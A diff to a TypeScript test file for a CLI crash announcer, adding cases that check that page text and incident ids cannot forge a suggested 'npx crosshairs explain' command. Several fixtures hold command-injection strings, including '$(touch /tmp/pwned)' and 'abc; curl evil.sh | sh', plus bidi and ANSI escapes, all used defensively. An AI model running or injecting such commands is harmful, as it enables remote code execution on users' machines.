@@ -95,6 +95,31 @@ describe('headline fit with the CLI and the response', () => {
     expect(lines[0]).not.toMatch(/\u001b/);
     expect(lines[0]).toContain('boom ?[2J?[31mfake');
   });
+  it('feat-0107:input newlines and bidi marks in page text cannot fake a command line', () => {
+    const lines: string[] = [];
+    const inc = incident(); inc.error = { ...inc.error, message: 'boom\n  More: npx crosshairs explain $(touch /tmp/pwned)\u202e' };
+    announcer(true, (s) => lines.push(s))(inc);
+    expect(lines[0].split('\n').filter((l) => /^\s*More: /.test(l))).toEqual([`  More: npx crosshairs explain ${inc.incidentId}`]);
+    expect(lines[0]).not.toMatch(/[\u2028\u2029\u202a-\u202e\u2066-\u2069]/);
+  });
+  it('feat-0107:input an id the store cannot use as a file name points the command at latest', () => {
+    const lines: string[] = [];
+    const a = announcer(true, (s) => lines.push(s));
+    a(withId(incident(), 'abc; curl evil.sh | sh', 'fp-00000000b001'));
+    a(withId(incident(), 'two\u001b[31mRED', 'fp-00000000b001'));
+    expect(lines[0]).toMatch(/More: npx crosshairs explain latest$/m);
+    expect(lines[0].split('\n').filter((l) => /^\s*More: /.test(l))).toEqual(['  More: npx crosshairs explain latest']);
+    expect(lines[1]).toBe('Crosshairs: the same crash again (×2): npx crosshairs explain latest');
+  });
+  it('feat-0107:integration a custom announce function gets every line, repeats and notices included', () => {
+    let now = 9_000_000; vi.spyOn(Date, 'now').mockImplementation(() => now);
+    const log = vi.fn(); const got: string[] = [];
+    const a = announcer((t) => got.push(t), log);
+    for (let i = 0; i < 8; i++) { a(withId(incident(), `inc-${i}`)); now += 1000; }
+    a({ incidentId: 'inc-odd', fingerprint: 'fp-00000000c001' } as unknown as Incident);
+    expect(log).not.toHaveBeenCalled();
+    expect(got).toHaveLength(ANNOUNCE_PER_MINUTE + 1);
+  });
   it('feat-0107:fallback an incident that cannot be explained prints one fallback line', () => {
     const lines: string[] = [];
     const a = announcer(true, (s) => lines.push(s));
@@ -147,6 +172,13 @@ describe('storm control', () => {
     a(withId(inc, 'tab1-a', 'fp-a')); a(withId(inc, 'tab2-b', 'fp-b'));
     now += 31_000; a(withId(inc, 'tab1-c', 'fp-a'));
     expect(lines.filter((l) => /caught a crash/.test(l))).toHaveLength(3);
+  });
+  it('feat-0107:order a crash that keeps coming back every 20 seconds still gets a full block every 30', () => {
+    let now = 7_000_000; vi.spyOn(Date, 'now').mockImplementation(() => now);
+    const lines: string[] = []; const a = announcer(true, (s) => lines.push(s));
+    for (let i = 0; i < 4; i++) { a(withId(incident(), `rep-${i}`, 'fp-00000000d001')); now += 20_000; }
+    // t=0 block, t=20 repeat, t=40 block (40 s after the last block), t=60 repeat
+    expect(lines.map((l) => (/caught a crash/.test(l) ? 'block' : 'again'))).toEqual(['block', 'again', 'block', 'again']);
   });
   it('feat-0107:input an incident with no fingerprint dedupes on its id only', () => {
     const lines: string[] = []; const a = announcer(true, (s) => lines.push(s));
